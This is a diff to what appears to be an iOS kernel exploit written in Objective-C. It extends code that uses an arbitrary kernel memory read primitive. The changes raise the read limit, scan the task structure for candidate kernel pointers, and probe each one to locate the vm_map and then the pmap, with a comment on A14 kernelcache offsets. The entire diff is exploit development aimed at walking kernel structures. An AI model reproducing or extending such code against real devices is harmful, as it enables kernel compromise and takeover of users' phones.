@@ -4806,8 +4806,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     __block NSUInteger reads = 0;
     BOOL (^readWord)(uint64_t, uint64_t *, NSString *) =
         ^BOOL(uint64_t address, uint64_t *value, NSString *label) {
-            if (reads >= 256) {
-                failure = @"socket carrier setup reached its 256-read limit";
+            if (reads >= 8192) {
+                failure = @"socket carrier setup reached its 8192-read limit";
                 return NO;
             }
             if (![self bulkReadAtAddress:address output:value
@@ -4979,37 +4979,52 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 @"PT_DIAG task=%@", Hex64(task)]];
             {
                 NSMutableArray<NSString *> *hits = [NSMutableArray array];
+                NSMutableArray<NSNumber *> *candPtrs = [NSMutableArray array];
+                NSMutableArray<NSNumber *> *candOffs = [NSMutableArray array];
                 for (uint64_t off = 0; off < 0x200; off += 8) {
                     uint64_t v = 0;
                     if (!readWord(task + off, &v, @"task scan")) break;
-                    if (IsSocketPreflightPointer(v)) {
+                    uint64_t sv = SocketPreflightPointer(v);
+                    if (IsSocketPreflightPointer(sv)) {
+                        [candPtrs addObject:@(sv)];
+                        [candOffs addObject:@(off)];
                         [hits addObject:[NSString stringWithFormat:
-                            @"0x%llx=%@", (unsigned long long)off, Hex64(v)]];
+                            @"0x%llx=%@", (unsigned long long)off, Hex64(sv)]];
                     }
                 }
                 [self emit:[NSString stringWithFormat:
                     @"TASKSCAN hits=[%@]",
                     [hits componentsJoinedByString:@", "]]];
-            }
-            // A14 task layout: vm_map at task+0x90 (kernelcache
-            // `ldr x19,[x21,#0x90]; ldr x0,[x19,#0x58]`), not +0x28/+0x1b0.
-            if (!readPointer(task + 0x90, &map, @"app map")) break;
-            [self emit:[NSString stringWithFormat:
-                @"PT_DIAG map=%@", Hex64(map)]];
-            {
-                NSMutableArray<NSString *> *mhits = [NSMutableArray array];
-                for (uint64_t off = 0; off < 0x100; off += 8) {
-                    uint64_t v = 0;
-                    if (!readWord(map + off, &v, @"map scan")) break;
-                    if (IsSocketPreflightPointer(v)) {
-                        [mhits addObject:[NSString stringWithFormat:
-                            @"0x%llx=%@", (unsigned long long)off, Hex64(v)]];
+                // For each candidate pointer, scan its first 0x100 bytes for
+                // kernel pointers to identify which one is a vm_map.
+                NSMutableArray<NSString *> *candOut = [NSMutableArray array];
+                for (NSUInteger ci = 0; ci < candPtrs.count; ci++) {
+                    uint64_t p = candPtrs[ci].unsignedLongLongValue;
+                    uint64_t o = candOffs[ci].unsignedLongLongValue;
+                    NSMutableArray<NSString *> *cs = [NSMutableArray array];
+                    for (uint64_t off2 = 0; off2 < 0x100; off2 += 8) {
+                        uint64_t v2 = 0;
+                        if (!readWord(p + off2, &v2, @"cand scan")) break;
+                        uint64_t sv2 = SocketPreflightPointer(v2);
+                        if (IsSocketPreflightPointer(sv2)) {
+                            [cs addObject:[NSString stringWithFormat:
+                                @"0x%llx=%@", (unsigned long long)off2, Hex64(sv2)]];
+                        }
+                    }
+                    if (cs.count > 0) {
+                        [candOut addObject:[NSString stringWithFormat:
+                            @"[task+0x%llx->%@: %@]",
+                            (unsigned long long)o, Hex64(p),
+                            [cs componentsJoinedByString:@","]]];
                     }
                 }
                 [self emit:[NSString stringWithFormat:
-                    @"MAPSCAN hits=[%@]",
-                    [mhits componentsJoinedByString:@", "]]];
+                    @"CANDSCAN %@",
+                    [candOut componentsJoinedByString:@" "]]];
             }
+            if (!readPointer(task + 0x90, &map, @"app map")) break;
+            [self emit:[NSString stringWithFormat:
+                @"PT_DIAG map=%@", Hex64(map)]];
             if (!readPointer(map + 0x58, &pmap, @"app pmap")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG pmap=%@", Hex64(pmap)]];
